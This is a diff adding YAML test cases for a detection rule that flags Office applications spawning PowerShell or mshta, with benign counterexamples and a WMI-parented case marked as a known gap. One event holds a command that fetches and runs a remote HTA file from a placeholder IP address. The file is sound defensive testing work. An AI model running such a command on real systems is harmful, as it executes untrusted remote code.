@@ -1,0 +1,36 @@
+cases:
+- name: Word starts PowerShell
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe -c whoami
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+- name: Excel starts mshta
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\mshta.exe
+    CommandLine: mshta http://203.0.113.10/a.hta
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE
+- name: Word starts the splwow64 print helper
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\splwow64.exe
+    CommandLine: splwow64.exe 12288
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+- name: user opens PowerShell
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe
+    ParentImage: C:\Windows\explorer.exe
+- name: macro starts the shell through WMI
+  expect: known_gap
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    CommandLine: powershell.exe -c whoami
+    ParentImage: C:\Windows\System32\wbem\WmiPrvSE.exe
